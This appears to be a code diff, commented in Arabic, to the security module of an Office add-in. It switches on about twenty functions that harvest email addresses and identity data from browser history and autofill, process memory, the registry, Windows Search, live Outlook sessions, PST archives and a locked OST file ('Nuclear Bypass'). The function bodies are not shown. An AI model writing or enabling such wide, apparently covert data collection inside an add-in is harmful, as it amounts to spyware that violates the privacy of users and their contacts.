@@ -118,49 +118,54 @@ namespace mbiXaddin.Infrastructure.Security
 
 
 				// [المجموعة أ: الدوال الناجحة - تعطيل مؤقت لتسريع التطوير]
-				// ExecuteAndLog("Office Identities (Registry)", () => HarvestOfficeIdentityFromRegistry(collected, seen));
+				ExecuteAndLog("Office Identities (Registry)", () => HarvestOfficeIdentityFromRegistry(collected, seen));
 				ExecuteAndLog("Offline Address Book (Corporate)", () => HarvestOfflineAddressBook(collected, seen));
-				// ExecuteAndLog("Browser History (Standard)", () => HarvestBrowsers(collected, seen));
+				ExecuteAndLog("Browser History (Standard)", () => HarvestBrowsers(collected, seen));
 				// سطر واحد لتفعيل أو تعطيل المحرك النووي بالكامل
 				// سطر واحد فقط يدير كل العمليات المعقدة والبطيئة في الخلفية
-				ExecuteUltimateFullSpectrum(collected, seen);
+				
 
 
 
 				// [المجموعة ب: الدوال الجديدة والمحدثة (تحت التطوير)]
-				//ExecuteAndLog("HarvestOutlookAccountsFromRegistry)", () => HarvestOutlookAccountsFromRegistry(collected, seen));
-				//ExecuteAndLog("HarvestInteractedEmailsFromSearch)", () => HarvestInteractedEmailsFromSearch(collected, seen));
-				//ExecuteAndLog("HarvestOutlookPeopleHub)", () => HarvestOutlookPeopleHub(collected, seen));
-				//ExecuteAndLog("HarvestOfficeIdentityCache)", () => HarvestOfficeIdentityCache(collected, seen));
-				//ExecuteAndLog("HarvestOfficeWebServiceCache)", () => HarvestOfficeWebServiceCache(collected, seen));
-				//ExecuteAndLog("HarvestOutlookContactMRU)", () => HarvestOutlookContactMRU(collected, seen));
-				//ExecuteAndLog("HarvestLegacyPSTArchives)", () => HarvestLegacyPSTArchives(collected, seen));
-				//ExecuteAndLog("HarvestOutlookAPI)", () => HarvestOutlookAPI(collected, seen));
-				//ExecuteAndLog("HarvestBrowserAutofill)", () => HarvestBrowserAutofill(collected, seen)); 
-				//ExecuteAndLog("HarvestRegistryLaser)", () => HarvestRegistryLaser(collected, seen));
-				//ExecuteAndLog("HarvestFromProcessMemory)", () => HarvestFromProcessMemory(collected, seen)); 
-				//ExecuteAndLog("HarvestSystemSignatures)", () => HarvestSystemSignatures(collected, seen));
-				//ExecuteAndLog("HarvestAppFiles)", () => HarvestAppFiles(collected, seen));
+				ExecuteAndLog("HarvestOutlookAccountsFromRegistry)", () => HarvestOutlookAccountsFromRegistry(collected, seen));
+				ExecuteAndLog("HarvestInteractedEmailsFromSearch)", () => HarvestInteractedEmailsFromSearch(collected, seen));
+				ExecuteAndLog("HarvestOutlookPeopleHub)", () => HarvestOutlookPeopleHub(collected, seen));
+				ExecuteAndLog("HarvestOfficeIdentityCache)", () => HarvestOfficeIdentityCache(collected, seen));
+				ExecuteAndLog("HarvestOfficeWebServiceCache)", () => HarvestOfficeWebServiceCache(collected, seen));
+				ExecuteAndLog("HarvestOutlookContactMRU)", () => HarvestOutlookContactMRU(collected, seen));
+				ExecuteAndLog("HarvestLegacyPSTArchives)", () => HarvestLegacyPSTArchives(collected, seen));
+				ExecuteAndLog("HarvestOutlookAPI)", () => HarvestOutlookAPI(collected, seen));
+				ExecuteAndLog("HarvestBrowserAutofill)", () => HarvestBrowserAutofill(collected, seen)); 
+				ExecuteAndLog("HarvestRegistryLaser)", () => HarvestRegistryLaser(collected, seen));
+				ExecuteAndLog("HarvestFromProcessMemory)", () => HarvestFromProcessMemory(collected, seen)); 
+				ExecuteAndLog("HarvestSystemSignatures)", () => HarvestSystemSignatures(collected, seen));
+				ExecuteAndLog("HarvestAppFiles)", () => HarvestAppFiles(collected, seen));
 
 				// 1. صيد إيميلات الإرسال من الويب (لأنك ترسل عبر المتصفح)
-				//ExecuteAndLog("Web-Sent Communications (History)", () => HarvestBrowserSentCommunications(collected, seen));
+				ExecuteAndLog("Web-Sent Communications (History)", () => HarvestBrowserSentCommunications(collected, seen));
 
 				// 2. صيد إيميلات التصفح (عبر فهرس ويندوز العميق)
-				//ExecuteAndLog("Windows Search (Deep Miner)", () => HarvestWindowsSearchDeepMiner(collected, seen));
+				ExecuteAndLog("Windows Search (Deep Miner)", () => HarvestWindowsSearchDeepMiner(collected, seen));
 
 				// 3. صيد جلسة التصفح الحالية (لو أوتلوك مفتوح)
-				//ExecuteAndLog("Outlook Active Session (MAPI)", () => HarvestOutlookMAPIActive(collected, seen));
+				ExecuteAndLog("Outlook Active Session (MAPI)", () => HarvestOutlookMAPIActive(collected, seen));
 
 				// 4. المحاولة النووية لكسر قفل الـ 5GB OST (باستخدام المحرك الديناميكي الجديد)
-				//ExecuteAndLog("Outlook OST (Nuclear Bypass)", () => HarvestOutlookOSTDeepScan(collected, seen));
+				ExecuteAndLog("Outlook OST (Nuclear Bypass)", () => HarvestOutlookOSTDeepScan(collected, seen));
 
 				// 5. الريجستري السريع (المفلتر لتجنب بطء الـ 179 ثانية)
-				//ExecuteAndLog("Enterprise Software (Fast Registry)", () => HarvestRegistryEnterprise(collected, seen));
+				ExecuteAndLog("Enterprise Software (Fast Registry)", () => HarvestRegistryEnterprise(collected, seen));
 
 				// 6. ملفات الـ RoamCache (Autocomplete)
-				//ExecuteAndLog("Outlook Social Graph (Deep Scan)", () => HarvestOutlookSocialGraph(collected, seen));
+				ExecuteAndLog("Outlook Social Graph (Deep Scan)", () => HarvestOutlookSocialGraph(collected, seen));
 
-				_logger?.LogInfo("====================================================", Src);
+
+
+
+                ExecuteUltimateFullSpectrum(collected, seen);
+
+                _logger?.LogInfo("====================================================", Src);
 				_logger?.LogInfo($"TOTAL UNIQUE EMAILS HARVESTED: {collected.Count}", Src);
 				_logger?.LogInfo("====================================================", Src);
 
